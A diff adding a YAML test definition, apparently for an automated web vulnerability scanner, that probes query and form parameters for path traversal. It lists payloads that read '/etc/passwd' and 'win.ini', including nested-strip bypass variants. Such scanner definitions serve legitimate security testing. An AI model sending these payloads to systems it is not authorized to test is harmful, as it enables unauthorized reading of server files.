@@ -1,0 +1,38 @@
+id: path_traversal_nested
+name: Arbitrary File Read via Path Traversal
+category: PATH_TRAVERSAL
+description: Tests relative traversal sequences, deep directory traversals, and nested stripping bypasses (....//).
+wstg_id: WSTG-INPV-12
+portswigger_category: file-path-traversal
+severity: HIGH
+triggers:
+  param_names:
+    - file
+    - filename
+    - page
+    - path
+    - doc
+    - document
+    - folder
+    - root
+    - dir
+    - view
+    - image
+    - img
+  param_locations:
+    - query
+    - form_body
+mutations:
+  - label: relative_posix_passwd
+    value: "../../../../etc/passwd"
+  - label: deep_posix_passwd
+    value: "../../../../../../../../etc/passwd"
+  - label: nested_strip_bypass
+    value: "....//....//....//....//etc/passwd"
+  - label: relative_win_ini
+    value: "..\\..\\..\\..\\windows\\win.ini"
+  - label: nested_win_bypass
+    value: "....\\\\....\\\\....\\\\windows\\\\win.ini"
+rag_query: directory path traversal dot dot slash etc passwd
+invariant_type: lfi_invariant
+repeater_tab_prefix: AI-PATH_TRAVERSAL
